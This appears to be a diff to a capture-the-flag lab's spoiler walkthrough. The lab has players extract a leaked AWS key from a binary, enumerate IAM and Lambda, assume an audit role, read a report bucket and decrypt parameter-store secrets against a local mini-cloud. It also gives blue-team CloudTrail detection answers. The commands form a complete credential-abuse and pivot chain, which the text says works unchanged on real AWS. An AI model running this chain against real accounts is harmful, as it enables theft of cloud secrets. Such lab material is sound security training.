@@ -1,6 +1,7 @@
 # Full walkthrough (SPOILERS)
 
 Names below use `<lab>` for the deployment prefix (for example `ctflab-a1b2c3`).
+You'll find the real values in the Lambda's environment variables in Stage 2.
 
 ## Stage 1: Ghidra
 
@@ -25,42 +26,44 @@ python3 -I solutions/extract_keys.py challenge/build/pk-updater
 5. Flag 1: `./challenge/build/pk-updater --diag`, or read `build_tag`, which
    writes the flag one byte at a time in shuffled order.
 
+All stages use `labctl` against the local mini-cloud (`make up`). The real
+AWS CLI commands are identical in shape — swap `./labctl` for `aws` and point
+at a real account.
+
 ## Stage 2: enumeration
 
 ```bash
-aws configure --profile leaked
-aws sts get-caller-identity --profile leaked
-aws iam get-user --profile leaked                       # user is /svc/<lab>-svc-updater
-aws iam list-user-policies --user-name <lab>-svc-updater --profile leaked
-aws iam get-user-policy --user-name <lab>-svc-updater --policy-name updater-runtime --profile leaked
-aws lambda list-functions --profile leaked
-aws lambda get-function --function-name <lab>-telemetry-sync --profile leaked > fn.json
-jq -r .Configuration.Environment.Variables fn.json       # BUILD_TAG = flag 2
-curl -s -o code.zip "$(jq -r .Code.Location fn.json)" && unzip -p code.zip handler.py
+./labctl configure --profile leaked          # paste the recovered key
+./labctl --profile leaked sts get-caller-identity          # user is /svc/<lab>-svc-updater
+./labctl --profile leaked iam list-user-policies
+./labctl --profile leaked iam get-user-policy --policy-name updater-runtime
+./labctl --profile leaked lambda list-functions
+./labctl --profile leaked lambda get-function --function-name <lab>-telemetry-sync
+#   -> Environment.Variables.BUILD_TAG = flag 2
+./labctl --profile leaked lambda get-function-code --function-name <lab>-telemetry-sync
+#   -> read the comments; note AUDIT_ROLE_ARN, AUDIT_EXTERNAL_ID, REPORT_BUCKET
 ```
 
 ## Stage 3: pivot
 
 ```bash
-eval "$(aws sts assume-role --profile leaked \
-  --role-arn "$(jq -r .Configuration.Environment.Variables.AUDIT_ROLE_ARN fn.json)" \
-  --external-id "$(jq -r .Configuration.Environment.Variables.AUDIT_EXTERNAL_ID fn.json)" \
+./labctl --profile leaked sts assume-role \
+  --role-arn <AUDIT_ROLE_ARN> \
+  --external-id <AUDIT_EXTERNAL_ID> \
   --role-session-name telemetry-sync-debug \
-  --query 'Credentials.[AccessKeyId,SecretAccessKey,SessionToken]' --output text \
-  | awk '{print "export AWS_ACCESS_KEY_ID="$1" AWS_SECRET_ACCESS_KEY="$2" AWS_SESSION_TOKEN="$3}')"
-unset AWS_PROFILE
-B=$(jq -r .Configuration.Environment.Variables.REPORT_BUCKET fn.json)
-aws s3 ls "s3://$B" --recursive
-aws s3 cp "s3://$B/reports/2026/q4/incident-notes.txt" -     # flag 3
+  --save-profile audit
+
+./labctl --profile audit s3 ls s3://<REPORT_BUCKET>
+./labctl --profile audit s3 cp s3://<REPORT_BUCKET>/reports/2026/q4/incident-notes.txt -
+#   -> flag 3   (the leaked profile is denied here; only the role can read it)
 ```
 
 ## Stage 4: loot
 
 ```bash
-aws ssm describe-parameters
-aws ssm get-parameters-by-path --path /<lab>/ --recursive --with-decryption \
-  --query 'Parameters[].[Name,Value]' --output text          # flag 4
-unset AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN
+./labctl --profile audit ssm describe-parameters
+./labctl --profile audit ssm get-parameters-by-path --path /<lab>/ --with-decryption
+#   -> /<lab>/breakglass/token = flag 4
 ```
 
 ## Blue team answers (how to get them)
@@ -68,13 +71,13 @@ unset AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN
 | Q | Query |
 |---|---|
 | 1–3 | D1, or `jq-hunts.sh` section 1 |
-| 4 | D2. `GetFunction20150331v2` means the code URL was issued. `GetFunctionConfiguration*` alone means config only. |
+| 4 | D2. A `GetFunction` event means the code URL was issued (the attacker read code, not just config). |
 | 5 | D3. `requestParameters.roleSessionName` and `externalId` are both logged. |
 | 6–8 | D4 (the join on `responseElements.credentials.accessKeyId`) |
-| 9 | D4's `minutes_to_first_use`, plus the gap from D1's first event to D5 |
+| 9 | the gap from D1's first event to D5 |
 
-`GetCallerIdentity` can show up as issued by the user itself, which makes it
-the classic "first call" of a leaked key.
+`GetCallerIdentity` is typically the first call a leaked key makes — the
+classic "who am I" of an attacker who just found credentials.
 
 ## Why each misconfiguration matters
 
